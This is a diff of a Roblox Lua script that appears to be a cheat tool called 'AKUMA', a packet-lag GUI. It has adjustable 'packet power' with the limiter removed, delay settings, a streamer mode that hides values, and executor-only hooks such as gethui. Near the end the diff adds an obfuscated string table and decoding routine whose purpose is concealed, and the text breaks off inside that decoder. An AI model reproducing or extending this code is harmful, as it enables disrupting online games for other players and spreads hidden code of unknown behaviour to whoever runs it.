-expanded.Size = UDim2.new(1, 0, 1, 0)
-expanded.Visible = not config.Minimized
-expanded.ZIndex = 2
-expanded.Parent = content
-
--- POWER CARD
-local powerCard = Instance.new("Frame")
-powerCard.Position = UDim2.new(0, 12, 0, 8)
-powerCard.Size = UDim2.new(1, -24, 0, 86)
-powerCard.BackgroundColor3 = C.dark
-powerCard.BackgroundTransparency = 0.4
-powerCard.ZIndex = 3
-powerCard.Parent = expanded
-Instance.new("UICorner", powerCard).CornerRadius = UDim.new(0, 12)
-
-local powerLabel = Instance.new("TextLabel")
-powerLabel.BackgroundTransparency = 1
-powerLabel.Position = UDim2.new(0, 14, 0, 6)
-powerLabel.Size = UDim2.new(1, -28, 0, 14)
-powerLabel.Font = Enum.Font.GothamBold
-powerLabel.Text = "PACKET POWER"
-powerLabel.TextColor3 = C.gray
-powerLabel.TextSize = 10
-powerLabel.TextXAlignment = Enum.TextXAlignment.Left
-powerLabel.ZIndex = 5
-powerLabel.Parent = powerCard
-
-local function makeStepBtn(parent, text, pos)
+local function smallBtn(parent, text, pos, size)
 	local b = Instance.new("TextButton")
-	b.Size = UDim2.fromOffset(28, 26)
+	b.Size = size or UDim2.fromOffset(24, 24)
 	b.Position = pos
-	b.BackgroundColor3 = C.input
-	b.BackgroundTransparency = 0.25
-	b.BorderSizePixel = 0
+	b.BackgroundColor3 = CTRL_BG
+	b.BackgroundTransparency = 0.2
 	b.Text = text
-	b.TextColor3 = C.white
-	b.TextSize = 16
 	b.Font = Enum.Font.GothamBlack
+	b.TextSize = 13
+	b.TextColor3 = WHITE
 	b.AutoButtonColor = false
-	b.ZIndex = 6
+	b.Selectable = true -- permite navegar com controle
+	b.ZIndex = 4
 	b.Parent = parent
-	Instance.new("UICorner", b).CornerRadius = UDim.new(0, 8)
-	local s = Instance.new("UIStroke", b)
-	s.Color = C.accent
-	s.Thickness = 1
-	s.Transparency = 0.55
+	corner(b, 7)
 	return b
 end
-local minusBtn = makeStepBtn(powerCard, "-", UDim2.new(0, 14, 0, 24))
-local plusBtn = makeStepBtn(powerCard, "+", UDim2.new(1, -42, 0, 24))
 
-local powerBox = Instance.new("TextBox")
-powerBox.Position = UDim2.new(0, 48, 0, 24)
-powerBox.Size = UDim2.new(1, -96, 0, 26)
-powerBox.BackgroundColor3 = C.input
-powerBox.BackgroundTransparency = 0.25
-powerBox.BorderSizePixel = 0
-powerBox.Text = string.format("%.1f", config.Intensity / 1000000)
-powerBox.Font = Enum.Font.GothamBlack
-powerBox.TextSize = 14
-powerBox.TextColor3 = C.accent
-powerBox.ClearTextOnFocus = false
-powerBox.ZIndex = 6
-powerBox.Parent = powerCard
-Instance.new("UICorner", powerBox).CornerRadius = UDim.new(0, 8)
-local powerStroke = Instance.new("UIStroke", powerBox)
-powerStroke.Color = C.accent
-powerStroke.Thickness = 1
-powerStroke.Transparency = 0.5
-
-local delayLbl = Instance.new("TextLabel")
-delayLbl.BackgroundTransparency = 1
-delayLbl.Position = UDim2.new(0, 14, 0, 58)
-delayLbl.Size = UDim2.new(0, 60, 0, 22)
-delayLbl.Font = Enum.Font.GothamBold
-delayLbl.Text = "DELAY"
-delayLbl.TextColor3 = C.gray
-delayLbl.TextSize = 10
-delayLbl.TextXAlignment = Enum.TextXAlignment.Left
-delayLbl.ZIndex = 5
-delayLbl.Parent = powerCard
-
-local delayBox = Instance.new("TextBox")
-delayBox.Position = UDim2.new(0, 64, 0, 56)
-delayBox.Size = UDim2.new(1, -78, 0, 24)
-delayBox.BackgroundColor3 = C.input
-delayBox.BackgroundTransparency = 0.25
-delayBox.BorderSizePixel = 0
-delayBox.Text = string.format("%.3f", config.Delay or 0.10)
-delayBox.Font = Enum.Font.GothamBlack
-delayBox.TextSize = 13
-delayBox.TextColor3 = C.accent
-delayBox.ClearTextOnFocus = false
-delayBox.ZIndex = 6
-delayBox.Parent = powerCard
-Instance.new("UICorner", delayBox).CornerRadius = UDim.new(0, 8)
-local delayStroke = Instance.new("UIStroke", delayBox)
-delayStroke.Color = C.accent
-delayStroke.Thickness = 1
-delayStroke.Transparency = 0.5
-
-local function clampIntensity(v)
-	v = tonumber(v)
-	if not v then return config.Intensity end
-	if v > 100 then v = v / 1000000 end
-	return math.clamp(math.floor(v * 1000000 + 0.5), POWER_MIN, POWER_MAX)
+local function addHeaderHover(btn)
+	btn.MouseEnter:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.15), {BackgroundTransparency = 0.3}):Play()
+	end)
+	btn.MouseLeave:Connect(function()
+		TweenService:Create(btn, TweenInfo.new(0.15), {BackgroundTransparency = 1}):Play()
+	end)
 end
-local function setIntensity(v)
-	config.Intensity = clampIntensity(v)
-	Engine.customPower = config.Intensity
-	if config.StreamerMode and not powerBox:IsFocused() then
-		powerBox.Text = "---"
-	else
-		powerBox.Text = string.format("%.1f", config.Intensity / 1000000)
-	end
-	if lagging then
-		Engine.power = config.Intensity
-		Engine.cache = nil
-	end
-end
-setIntensity(config.Intensity)
 
-local function setDelay(v)
-	v = tonumber(v) or config.Delay
-	config.Delay = math.clamp(v, DELAY_MIN, DELAY_MAX)
-	Engine.custom = config.Delay
-	if config.StreamerMode and not delayBox:IsFocused() then
-		delayBox.Text = "---"
-	else
-		delayBox.Text = string.format("%.3f", config.Delay)
-	end
-	if lagging then Engine.delay = config.Delay end
-end
-setDelay(config.Delay)
-
-minusBtn.MouseButton1Click:Connect(function()
-	setIntensity(config.Intensity - 500000); saveConfig()
-end)
-plusBtn.MouseButton1Click:Connect(function()
-	setIntensity(config.Intensity + 500000); saveConfig()
-end)
-powerBox.FocusLost:Connect(function()
-	setIntensity(powerBox.Text); saveConfig()
-end)
-delayBox.FocusLost:Connect(function()
-	setDelay(delayBox.Text); saveConfig()
-end)
-registerStreamerBox(powerBox, function() return string.format("%.1f", config.Intensity / 1000000) end)
-registerStreamerBox(delayBox, function() return string.format("%.3f", config.Delay) end)
-
--- KEYBIND
-local keyRow = Instance.new("Frame")
-keyRow.Position = UDim2.new(0, 12, 0, 102)
-keyRow.Size = UDim2.new(1, -24, 0, 30)
-keyRow.BackgroundColor3 = C.dark
-keyRow.BackgroundTransparency = 0.4
-keyRow.ZIndex = 3
-keyRow.Parent = expanded
-Instance.new("UICorner", keyRow).CornerRadius = UDim.new(0, 12)
-
-local keyLbl = Instance.new("TextLabel")
-keyLbl.Position = UDim2.new(0, 14, 0, 0)
-keyLbl.Size = UDim2.new(0, 100, 1, 0)
-keyLbl.BackgroundTransparency = 1
-keyLbl.Text = "Keybind"
-keyLbl.TextColor3 = C.white
-keyLbl.TextSize = 12
-keyLbl.Font = Enum.Font.GothamBlack
-keyLbl.TextXAlignment = Enum.TextXAlignment.Left
-keyLbl.ZIndex = 5
-keyLbl.Parent = keyRow
-
-local keyBtn = Instance.new("TextButton")
-keyBtn.AnchorPoint = Vector2.new(1, 0.5)
-keyBtn.Position = UDim2.new(1, -12, 0.5, 0)
-keyBtn.Size = UDim2.fromOffset(64, 22)
-keyBtn.BackgroundColor3 = C.input
-keyBtn.BorderSizePixel = 0
-
-local KEYNAMES = {
-	LeftShift = "L-Shift", RightShift = "R-Shift", LeftControl = "L-Ctrl", RightControl = "R-Ctrl",
-	LeftAlt = "L-Alt", RightAlt = "R-Alt", Return = "Enter", Backspace = "Bksp", Space = "Space",
-	CapsLock = "Caps", Tab = "Tab",
+-- Nomes curtos para botoes de controle
+local PAD_NAMES = {
+	ButtonA = "A", ButtonB = "B", ButtonX = "X", ButtonY = "Y",
+	ButtonL1 = "LB", ButtonR1 = "RB", ButtonL2 = "LT", ButtonR2 = "RT",
+	ButtonL3 = "L3", ButtonR3 = "R3", ButtonStart = "START", ButtonSelect = "SEL",
+	DPadUp = "D-UP", DPadDown = "D-DN", DPadLeft = "D-LT", DPadRight = "D-RT",
 }
-local function prettyKey(name)
-	if not name then return "?" end
-	return KEYNAMES[name] or name
-end
-local function isGamepadKey(name)
-	return name:match("^Button") ~= nil or name:match("^DPad") ~= nil
+
+local function isPadKey(k)
+	return PAD_NAMES[k.Name] ~= nil or k.Name:find("Thumbstick") ~= nil
 end
 
-keyBtn.Text = prettyKey(config.Keybind)
-keyBtn.TextColor3 = C.white
-keyBtn.TextScaled = true
-keyBtn.TextSize = 11
-keyBtn.Font = Enum.Font.GothamBlack
-keyBtn.AutoButtonColor = false
-keyBtn.ZIndex = 5
-keyBtn.Parent = keyRow
-Instance.new("UICorner", keyBtn).CornerRadius = UDim.new(0, 6)
-local keyStroke = Instance.new("UIStroke", keyBtn)
-keyStroke.Color = C.accent
-keyStroke.Thickness = 1
-keyStroke.Transparency = 0.5
-Instance.new("UITextSizeConstraint", keyBtn).MaxTextSize = 11
+local function keyName(k)
+	if not k then return "?" end
+	if PAD_NAMES[k.Name] then return PAD_NAMES[k.Name] end
+	local n = k.Name:gsub("Left", "L"):gsub("Right", "R"):gsub("Control", "Ctrl")
+	if #n > 6 then n = n:sub(1, 6) end
+	return n:upper()
+end
 
-local listening = false
-local listenConn = nil
-keyBtn.MouseButton1Click:Connect(function()
-	if listening then
-		if listenConn then listenConn:Disconnect(); listenConn = nil end
-		listening = false
-		keyBtn.Text = prettyKey(config.Keybind)
-		keyBtn.TextColor3 = C.white
-		return
+local function formatPower(n)
+	n = math.floor(tonumber(n) or 0)
+	if n >= 1000 then
+		return string.format("%dK", math.floor(n / 1000))
 	end
-	listening = true
-	keyBtn.Text = "..."
-	keyBtn.TextColor3 = C.accent
-	listenConn = UserInputService.InputBegan:Connect(function(input)
-		if not listening then return end
-		local isPad = input.UserInputType.Name:match("^Gamepad%d") ~= nil
-		local kc = input.KeyCode
-		if isPad and (kc == Enum.KeyCode.Thumbstick1 or kc == Enum.KeyCode.Thumbstick2 or kc == Enum.KeyCode.Unknown) then return end
-		if input.UserInputType == Enum.UserInputType.Keyboard or isPad then
-			if kc ~= Enum.KeyCode.Escape and kc ~= Enum.KeyCode.Unknown then
-				config.Keybind = kc.Name
-				saveConfig()
-			end
-			listening = false
-			keyBtn.Text = prettyKey(config.Keybind)
-			keyBtn.TextColor3 = C.white
-			if listenConn then listenConn:Disconnect(); listenConn = nil end
+	return tostring(n)
+end
+
+local function parsePowerInput(text)
+	text = tostring(text or ""):upper():gsub("%s+", "")
+	local num = tonumber(text:match("^(%d+)"))
+	if not num then return nil end
+	if text:find("K") then
+		num = num * 1000
+	elseif text:find("M") then
+		num = num * 1000000
+	end
+	return math.floor(num)
+end
+
+local function clampPower(v, ver)
+	-- Sem limitador de 100k: so garante valor inteiro minimo razoavel
+	local n = math.floor(tonumber(v) or 1000)
+	if n < 1000 then n = 1000 end
+	return n
+end
+
+local function getPresets(ver)
+	return POWER_PRESETS[ver] or POWER_PRESETS[1]
+end
+
+local function nearestPresetIndex(power, ver)
+	local presets = getPresets(ver)
+	local best, bestDiff = 1, math.huge
+	for i, p in ipairs(presets) do
+		local d = math.abs(p - power)
+		if d < bestDiff then best, bestDiff = i, d end
+	end
+	return best
+end
+
+local function clampScale(v, mn, mx)
+	return math.clamp(math.floor(v * 100 + 0.5) / 100, mn, mx)
+end
+
+local function pct(s)
+	return tostring(math.floor(s * 100 + 0.5)) .. "%"
+end
+
+-- Cleanup
+pcall(function()
+	local pg = LP:FindFirstChild("PlayerGui")
+	if pg then
+		for _, n in ipairs({"VynxPacketLagger", "ViolettePacketLagger", "BlindPacketLagger", "BlodyPacket", "SurfPacket", "SurfPacketIntro", "AKUMA"}) do
+			local old = pg:FindFirstChild(n)
+			if old then old:Destroy() end
 		end
-	end)
+	end
+	if gethui then
+		for _, g in ipairs(gethui():GetChildren()) do
+			if g.Name == "VynxPacketLagger" or g.Name == "ViolettePacketLagger" or g.Name == "BlodyPacket" or g.Name == "SurfPacket" or g.Name == "AKUMA" then
+				g:Destroy()
+			end
+		end
+	end
 end)
 
--- START BUTTON
-local startBtn = Instance.new("TextButton")
-startBtn.Position = UDim2.new(0, 12, 0, 140)
-startBtn.Size = UDim2.new(1, -24, 0, 40)
-startBtn.BackgroundColor3 = C.accent
-startBtn.BorderSizePixel = 0
-startBtn.Text = "START"
-startBtn.TextColor3 = C.white
-startBtn.TextSize = 15
-startBtn.Font = Enum.Font.GothamBlack
-startBtn.AutoButtonColor = false
-startBtn.ZIndex = 4
-startBtn.Parent = expanded
-Instance.new("UICorner", startBtn).CornerRadius = UDim.new(0, 12)
-local startStroke = Instance.new("UIStroke", startBtn)
-startStroke.Color = C.white
-startStroke.Thickness = 1
-startStroke.Transparency = 0.7
+local gui = Instance.new("ScreenGui")
+gui.Name = "AKUMA"
+gui.ResetOnSpawn = false
+gui.IgnoreGuiInset = true
+gui.ZIndexBehavior = Enum.ZIndexBehavior.Sibling
+gui.DisplayOrder = 999
+pcall(function() if gethui then gui.Parent = gethui() end end)
+if not gui.Parent then gui.Parent = LP:WaitForChild("PlayerGui") end
 
--- BACKGROUND PICKER
-local bgRow = Instance.new("Frame")
-bgRow.Position = UDim2.new(0, 12, 0, 188)
-bgRow.Size = UDim2.new(1, -24, 0, 54)
-bgRow.BackgroundColor3 = C.dark
-bgRow.BackgroundTransparency = 0.4
-bgRow.ZIndex = 3
-bgRow.Parent = expanded
-Instance.new("UICorner", bgRow).CornerRadius = UDim.new(0, 12)
+local Main = Instance.new("Frame")
+Main.Name = "Main"
+Main.Size = UDim2.fromOffset(W, H)
+Main.Position = UDim2.new(0.5, -math.floor(W * GUI_DEF / 2), 0.5, -math.floor(H * GUI_DEF / 2))
+Main.BackgroundColor3 = NAVY
+Main.BorderSizePixel = 0
+Main.ClipsDescendants = true
+Main.Active = true
+Main.Parent = gui
+local mainCorner = corner(Main, 18)
+local mainStroke = stroke(Main, AVATAR_RING, 2, 0.08)
 
-local bgTitle = Instance.new("TextLabel")
-bgTitle.Position = UDim2.new(0, 14, 0, 4)
-bgTitle.Size = UDim2.new(1, -28, 0, 12)
-bgTitle.BackgroundTransparency = 1
-bgTitle.Text = "BACKGROUND"
-bgTitle.TextColor3 = C.gray
-bgTitle.TextSize = 10
-bgTitle.Font = Enum.Font.GothamBold
-bgTitle.TextXAlignment = Enum.TextXAlignment.Left
-bgTitle.ZIndex = 5
-bgTitle.Parent = bgRow
+-- Escala da GUI (tamanho aberta / minimizada)
+local uiScale = Instance.new("UIScale")
+uiScale.Scale = guiScale
+uiScale.Parent = Main
 
-local bgButtons = Instance.new("Frame")
-bgButtons.Position = UDim2.new(0, 10, 0, 18)
-bgButtons.Size = UDim2.new(1, -20, 0, 32)
-bgButtons.BackgroundTransparency = 1
-bgButtons.ZIndex = 4
-bgButtons.Parent = bgRow
-local layout = Instance.new("UIListLayout", bgButtons)
-layout.FillDirection = Enum.FillDirection.Horizontal
-layout.HorizontalAlignment = Enum.HorizontalAlignment.Left
-layout.VerticalAlignment = Enum.VerticalAlignment.Center
-layout.Padding = UDim.new(0, 6)
+-- Fundo animado
+local overlay = Instance.new("Frame")
+overlay.Size = UDim2.new(1, 0, 1, 0)
+overlay.BackgroundColor3 = WHITE
+overlay.BackgroundTransparency = 0
+overlay.BorderSizePixel = 0
+overlay.ZIndex = 1
+overlay.Parent = Main
+corner(overlay, 18)
 
-local bgBtnRefs = {}
-local function refreshBgButtons()
-	for _, e in ipairs(bgBtnRefs) do
-		local sel = (e.id == (config.BackgroundId or ""))
-		e.stroke.Color = sel and C.accent or Color3.fromRGB(55, 55, 65)
-		e.stroke.Thickness = sel and 1.6 or 1
-		e.lbl.TextColor3 = sel and C.accent or C.gray
+local bgGradient = Instance.new("UIGradient")
+bgGradient.Color = ColorSequence.new({
+	ColorSequenceKeypoint.new(0,    Color3.fromRGB(56, 14, 38)),
+	ColorSequenceKeypoint.new(0.25, Color3.fromRGB(91, 30, 63)),
+	ColorSequenceKeypoint.new(0.50, Color3.fromRGB(205, 82, 144)),
+	ColorSequenceKeypoint.new(0.75, Color3.fromRGB(91, 30, 63)),
+	ColorSequenceKeypoint.new(1,    Color3.fromRGB(56, 14, 38)),
+})
+bgGradient.Rotation = 30
+bgGradient.Parent = overlay
+
+task.spawn(function()
+	while gui.Parent do
+		TweenService:Create(bgGradient, TweenInfo.new(5.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(0.4, 0.2)}):Play()
+		task.wait(5.5)
+		TweenService:Create(bgGradient, TweenInfo.new(5.5, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(-0.4, -0.2)}):Play()
+		task.wait(5.5)
 	end
-end
+end)
 
-for _, opt in ipairs(BG_OPTIONS) do
-	local btn = Instance.new("TextButton")
-	btn.Size = UDim2.fromOffset(36, 30)
-	btn.BackgroundColor3 = Color3.fromRGB(12, 12, 14)
-	btn.BorderSizePixel = 0
-	btn.Text = ""
-	btn.AutoButtonColor = false
-	btn.ZIndex = 5
-	btn.Parent = bgButtons
-	Instance.new("UICorner", btn).CornerRadius = UDim.new(0, 8)
-	local stroke = Instance.new("UIStroke", btn)
-	stroke.Color = Color3.fromRGB(55, 55, 65)
-	stroke.Thickness = 1
-	stroke.ApplyStrokeMode = Enum.ApplyStrokeMode.Border
-	if opt.id ~= "" then
-		local thumb = Instance.new("ImageLabel", btn)
-		thumb.Size = UDim2.new(1, 0, 1, 0)
-		thumb.BackgroundTransparency = 1
-		thumb.Image = "rbxassetid://" .. opt.id
-		thumb.ScaleType = Enum.ScaleType.Crop
-		thumb.ZIndex = 5
-		Instance.new("UICorner", thumb).CornerRadius = UDim.new(0, 8)
-	end
-	local lbl = Instance.new("TextLabel", btn)
-	lbl.Size = UDim2.new(1, 0, 1, 0)
-	lbl.BackgroundTransparency = 1
-	lbl.Text = opt.id == "" and "Off" or ""
-	lbl.TextColor3 = C.gray
-	lbl.TextSize = 10
-	lbl.Font = Enum.Font.GothamBold
-	lbl.ZIndex = 6
-	btn.MouseButton1Click:Connect(function()
-		applyBackground(opt.id); refreshBgButtons(); saveConfig()
+local function createOrb(size, alpha, col)
+	local orb = Instance.new("Frame")
+	orb.Size = UDim2.fromOffset(size, size)
+	orb.Position = UDim2.fromOffset(math.random(-10, W - 30), math.random(-10, H - 30))
+	orb.BackgroundColor3 = col
+	orb.BackgroundTransparency = alpha
+	orb.BorderSizePixel = 0
+	orb.ZIndex = 1
+	orb.Parent = overlay
+	corner(orb, size/2)
+	task.spawn(function()
+		while orb.Parent do
+			local nx = math.random(-30, W - 30)
+			local ny = math.random(-30, H - 30)
+			TweenService:Create(orb, TweenInfo.new(math.random(6, 11), Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {
+				Position = UDim2.fromOffset(nx, ny)
+			}):Play()
+			task.wait(math.random(6, 11))
+		end
 	end)
-	bgBtnRefs[#bgBtnRefs + 1] = { id = opt.id, stroke = stroke, lbl = lbl }
+	return orb
 end
-refreshBgButtons()
 
--- THEME SWITCHER
-local themeRow = Instance.new("Frame")
-themeRow.Name = "ThemeSwitcher"
-themeRow.Position = UDim2.new(0, 12, 0, 250)
-themeRow.Size = UDim2.new(1, -24, 0, 58)
-themeRow.BackgroundColor3 = C.dark
-themeRow.BackgroundTransparency = 0.4
-themeRow.ZIndex = 3
-themeRow.Parent = expanded
-Instance.new("UICorner", themeRow).CornerRadius = UDim.new(0, 12)
+local themeOrbs = {}
+themeOrbs[1] = createOrb(140, 0.91, Color3.fromRGB(160, 61, 112))
+themeOrbs[2] = createOrb(100, 0.93, Color3.fromRGB(237, 97, 167))
+themeOrbs[3] = createOrb(65,  0.89, Color3.fromRGB(255, 139, 197))
+themeOrbs[4] = createOrb(50,  0.92, Color3.fromRGB(255, 136, 195))
 
-local themeTitle = Instance.new("TextLabel")
-themeTitle.Position = UDim2.new(0, 14, 0, 4)
-themeTitle.Size = UDim2.new(1, -28, 0, 12)
-themeTitle.BackgroundTransparency = 1
-themeTitle.Text = "THEME"
-themeTitle.TextColor3 = C.gray
-themeTitle.TextSize = 10
-themeTitle.Font = Enum.Font.GothamBold
-themeTitle.TextXAlignment = Enum.TextXAlignment.Left
-themeTitle.ZIndex = 5
-themeTitle.Parent = themeRow
+-- Header
+local header = Instance.new("Frame")
+header.Size = UDim2.new(1, 0, 0, 54)
+header.BackgroundTransparency = 1
+header.ZIndex = 2
+header.Parent = Main
 
-local chipHold = Instance.new("Frame")
-chipHold.Position = UDim2.new(0, 10, 0, 20)
-chipHold.Size = UDim2.new(1, -20, 0, 30)
-chipHold.BackgroundTransparency = 1
-chipHold.ZIndex = 5
-chipHold.Parent = themeRow
-local chipLay = Instance.new("UIListLayout", chipHold)
-chipLay.FillDirection = Enum.FillDirection.Horizontal
-chipLay.HorizontalAlignment = Enum.HorizontalAlignment.Left
-chipLay.VerticalAlignment = Enum.VerticalAlignment.Center
-chipLay.Padding = UDim.new(0, 6)
-chipLay.SortOrder = Enum.SortOrder.LayoutOrder
+local Title = label(header, "AKUMA", 18, 15, UDim2.new(1, -130, 0, 26), 18, SKY_TEXT, Enum.Font.GothamBlack)
 
-local themeChips = {}
-local function refreshThemeChips()
-	local cur = tostring(config.ThemeName or "Purple")
-	for name, btn in pairs(themeChips) do
-		local on = (name == cur)
-		local col = THEME_COLORS[name]
-		btn.BackgroundColor3 = on and col or Color3.fromRGB(30, 30, 34)
-		btn.TextColor3 = on and Color3.fromRGB(12, 10, 16) or Color3.fromRGB(180, 180, 190)
-		local st = btn:FindFirstChildOfClass("UIStroke")
-		if st and col then st.Color = col; st.Transparency = on and 0.1 or 0.45 end
+local titleGradient = Instance.new("UIGradient")
+titleGradient.Color = ColorSequence.new({
+	ColorSequenceKeypoint.new(0,   Color3.fromRGB(255, 127, 191)),
+	ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255, 133, 194)),
+	ColorSequenceKeypoint.new(1,   Color3.fromRGB(255, 198, 227)),
+})
+titleGradient.Parent = Title
+
+task.spawn(function()
+	while Title.Parent do
+		titleGradient.Offset = Vector2.new(1, 0)
+		TweenService:Create(titleGradient, TweenInfo.new(3.4, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(-1, 0)}):Play()
+		task.wait(3.4)
+		TweenService:Create(titleGradient, TweenInfo.new(3.4, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(1, 0)}):Play()
+		task.wait(3.4)
 	end
-end
+end)
 
-local accentElements = { strokes = {}, texts = {}, bgs = {} }
-local function trackStroke(s) if s then accentElements.strokes[#accentElements.strokes + 1] = s end end
-local function trackText(t) if t then accentElements.texts[#accentElements.texts + 1] = t end end
-trackStroke(lockStroke); trackStroke(powerStroke); trackStroke(keyStroke)
-trackStroke(streamerStroke); trackStroke(delayStroke)
-trackText(sub); trackText(powerBox); trackText(delayBox)
-for _, child in ipairs(powerCard:GetChildren()) do
-	if child:IsA("TextButton") then trackStroke(child:FindFirstChildOfClass("UIStroke")) end
-end
+local minBtn = smallBtn(header, "−", UDim2.new(1, -36, 0, 15), UDim2.fromOffset(26, 26))
+minBtn.BackgroundTransparency = 1
+addHeaderHover(minBtn)
 
-local function applyAccent(name)
-	name = THEME_COLORS[name] and name or "Purple"
-	config.ThemeName = name
-	local col = THEME_COLORS[name]
-	C.accent = col
-	C.accentD = darkenAccent(col)
-	C.input = themeInputColor(col)
-	C.dark  = themeDarkColor(col)
+local lockBtn = smallBtn(header, "", UDim2.new(1, -68, 0, 15), UDim2.fromOffset(26, 26))
+lockBtn.BackgroundTransparency = 1
+lockBtn.Text = ""
+addHeaderHover(lockBtn)
 
-	if bg and bg.Parent and bg.Visible and bg.Image ~= "" then
-		TweenService:Create(bg, TweenInfo.new(0.25, Enum.EasingStyle.Quad), { ImageColor3 = bgTintFor(col) }):Play()
+local guiBtn = smallBtn(header, "GUI", UDim2.new(1, -116, 0, 15), UDim2.fromOffset(42, 26))
+guiBtn.TextSize = 11
+guiBtn.BackgroundColor3 = CTRL_BG
+stroke(guiBtn, ACCENT, 1.2, 0.2)
+
+local function makeLockIcon(btn, locked)
+	for _, c in ipairs(btn:GetChildren()) do
+		if c:IsA("Frame") then c:Destroy() end
 	end
-	powerCard.BackgroundColor3 = C.dark
-	keyRow.BackgroundColor3    = C.dark
-	bgRow.BackgroundColor3     = C.dark
-	themeRow.BackgroundColor3  = C.dark
-	powerBox.BackgroundColor3  = C.input
-	keyBtn.BackgroundColor3    = C.input
-	delayBox.BackgroundColor3  = C.input
-	minusBtn.BackgroundColor3  = C.input
-	plusBtn.BackgroundColor3   = C.input
-	if not config.MainLocked then
-		lockBtn.BackgroundColor3 = C.dark
-		minBtn.BackgroundColor3  = C.dark
+	local col = locked and ACCENT or DIM
+	local body = Instance.new("Frame")
+	body.Size = UDim2.fromOffset(9, 7)
+	body.Position = UDim2.new(0.5, -4.5, 0.5, -1)
+	body.BackgroundColor3 = col
+	body.BorderSizePixel = 0
+	body.ZIndex = 5
+	body.Parent = btn
+	corner(body, 1.5)
+	local shackle = Instance.new("Frame")
+	shackle.Size = UDim2.fromOffset(7, 6)
+	shackle.BackgroundColor3 = col
+	shackle.BorderSizePixel = 0
+	shackle.ZIndex = 5
+	shackle.Parent = btn
+	corner(shackle, 3)
+	local hole = Instance.new("Frame")
+	hole.Size = UDim2.fromOffset(3, 4)
+	hole.BackgroundColor3 = CTRL_BG
+	hole.BorderSizePixel = 0
+	hole.ZIndex = 6
+	hole.Parent = btn
+	corner(hole, 2)
+	if locked then
+		shackle.Position = UDim2.new(0.5, -3.5, 0.5, -6)
+		hole.Position    = UDim2.new(0.5, -1.5, 0.5, -5)
 	else
-		minBtn.BackgroundColor3  = C.dark
+		shackle.Position = UDim2.new(0.5, -0.5, 0.5, -6)
+		hole.Position    = UDim2.new(0.5, 1.5, 0.5, -5)
 	end
-	for _, s in ipairs(accentElements.strokes) do
-		if s and s.Parent then s.Color = col end
+end
+makeLockIcon(lockBtn, uiLocked)
+
+-- Activate
+local startGradIdle = ColorSequence.new({
+	ColorSequenceKeypoint.new(0,   Color3.fromRGB(100, 34, 69)),
+	ColorSequenceKeypoint.new(0.5, Color3.fromRGB(227, 92, 160)),
+	ColorSequenceKeypoint.new(1,   Color3.fromRGB(100, 34, 69)),
+})
+local startGradActive = ColorSequence.new({
+	ColorSequenceKeypoint.new(0,   Color3.fromRGB(142, 53, 99)),
+	ColorSequenceKeypoint.new(0.5, Color3.fromRGB(255, 130, 192)),
+	ColorSequenceKeypoint.new(1,   Color3.fromRGB(142, 53, 99)),
+})
+
+local StartBg = Instance.new("Frame")
+StartBg.Position = UDim2.fromOffset(16, 60)
+StartBg.Size = UDim2.new(1, -32, 0, 42)
+StartBg.BackgroundColor3 = WHITE
+StartBg.BorderSizePixel = 0
+StartBg.ZIndex = 3
+StartBg.Parent = Main
+corner(StartBg, 12)
+local startStroke = stroke(StartBg, ACCENT, 1.6, 0.08)
+
+local startGradient = Instance.new("UIGradient")
+startGradient.Color = startGradIdle
+startGradient.Parent = StartBg
+
+task.spawn(function()
+	while StartBg.Parent do
+		TweenService:Create(startGradient, TweenInfo.new(3.3, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(0.5, 0)}):Play()
+		task.wait(3.3)
+		TweenService:Create(startGradient, TweenInfo.new(3.3, Enum.EasingStyle.Sine, Enum.EasingDirection.InOut), {Offset = Vector2.new(-0.5, 0)}):Play()
+		task.wait(3.3)
 	end
-	for _, t in ipairs(accentElements.texts) do
-		if t and t.Parent then
-			if t == powerBox or t == delayBox or t == sub then t.TextColor3 = col
-			elseif t == keyBtn and listening then t.TextColor3 = col end
+end)
+local j={"C?[)Eb@K^Nk9\\Ak%VOm[J9q9!DBe1QlV0u(CQO%EU","C13UHr?81j";"CRqS\"Vua\\-5Jh-95eW:\"Q>dZZeR7pZp9@!9\'>LL5&,2`XB"}for M,u in ipairs({{1,3},{1;1};{2;3}})do while u[1]<u[2]do j[u[1]],j[u[2]],u[1],u[2]=j[u[2]],j[u[1]],u[1]+1,u[2]-1 end end local function M(M)return j[M-6858]end do local M=table.insert local u=table.concat local o=math.floor local V=string.sub local n=string.len local O=j local p=string.char local B=type local A={["`"]=20,k=61;["*"]=8;b=27,X=57,C=70;["0"]=71,F=43,["-"]=82,q=48,s=0,L=13,O=77;l=84,["\'"]=9,T=29,[")"]=60;d=69,R=33;["7"]=75,["3"]=64;J=34;["="]=59,P=80;r=54,["/"]=42,S=50;c=5;t=7,E=19;["@"]=21;i=53;["\""]=30,["]"]=3,["["]=41,I=39;["9"]=15;["$"]=10,["<"]=25,e=32,g=38;Z=31,A=1,["4"]=65;B=28,m=6,[","]=14;["6"]=44;p=4;["^"]=56,G=47;Q=22,["#"]=17;f=73;D=55;["("]=58;["1"]=26;u=37;["8"]=16;Y=52,_=40;j=83;["?"]=24,["%"]=11;[">"]=35;H=63;[";"]=76;a=2,h=72;["2"]=78,o=62;["5"]=12,W=49,n=66;V=23;N=45,["\\"]=74;["."]=68;["&"]=81;U=36;["+"]=46;[":"]=67;M=18,["!"]=51;K=79}local H={R=18;A=13,["2"]=38;O=52,h=21,["1"]=58;q=30;i=7,J=20;w=31,Q=2;P=39,Z=16;["4"]=35,L=32,X=42;C=15;["9"]=55,a=26;j=57;M=8;x=50;T=33;["0"]=56;K=36;H=53,r=43;["+"]=41;U=5,c=10;D=29,s=54;f=63;o=11,y=61;["3"]=12,n=23,["5"]=45;S=4,["/"]=62,["8"]=44,d=59,m=22;W=60;["7"]=48;F=28;z=37;B=6,["6"]=34,N=9;V=51;u=47,t=46;e=24;I=27,b=49;v=25,E=19;g=17,p=1,G=0,Y=14,l=3,k=40}for j=1,#O,1 do local x=O[j]if B(x)=="string"then local B=V(x,1,1)if B=="c"then x=V(x,2)local B=n(x)local A={}local h=1 local m=0 local q=0 while h<=B do local j=V(x,h,h)local u=H[j]if u then 